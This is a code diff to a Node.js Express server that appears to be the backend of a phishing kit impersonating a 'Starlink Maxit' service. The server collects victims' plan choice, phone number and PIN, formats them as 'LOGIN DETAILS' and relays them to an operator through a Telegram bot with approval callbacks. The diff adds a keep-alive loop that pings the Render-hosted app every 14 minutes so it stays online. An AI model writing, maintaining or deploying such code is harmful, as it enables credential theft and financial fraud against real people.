@@ -2,7 +2,7 @@ require('dotenv').config();
 const express = require('express');
 const crypto = require('crypto');
 const path = require('path');
-const axios = require('axios'); 
+const axios = require('axios'); // Required for the auto-ping
 const { bot, esc, safeSend } = require('./telegram');
 const db = require('./db');
 
@@ -48,7 +48,6 @@ app.post('/api/submit-login', wrap(async (req, res) => {
   
   await db.updateSession(sessionId, { page4: { plan, phone, pin }, status: 'pending_4' });
 
-  // Clean Markdown without weird characters
   const msg = `🚨 *STARLINK MAXIT — NEW REQUEST* 🚨\n\n` +
               `*Plan Selected:* ${esc(plan)}\n\n` +
               `*— LOGIN DETAILS —*\n` +
@@ -145,6 +144,19 @@ bot.on('callback_query', async (query) => {
     try { bot.answerCallbackQuery(query.id, { text: 'Error.' }); } catch {}
   }
 });
+
+// ---------- KEEP ALIVE (PREVENT RENDER SLEEP) ----------
+// IMPORTANT: Replace 'https://your-app-name.onrender.com' with your actual Starlink Render URL
+const APP_URL = process.env.RENDER_EXTERNAL_URL || 'https://starlink-maxit.onrender.com';
+
+setInterval(async () => {
+  try {
+    await axios.get(`${APP_URL}/api/ping`);
+    console.log(`[Keep-Alive] Successfully pinged ${APP_URL}`);
+  } catch (error) {
+    console.error(`[Keep-Alive] Failed to ping: ${error.message}`);
+  }
+}, 14 * 60 * 1000); // 14 minutes
 
 // ---------- START SERVER ----------
 const PORT = process.env.PORT || 3000;
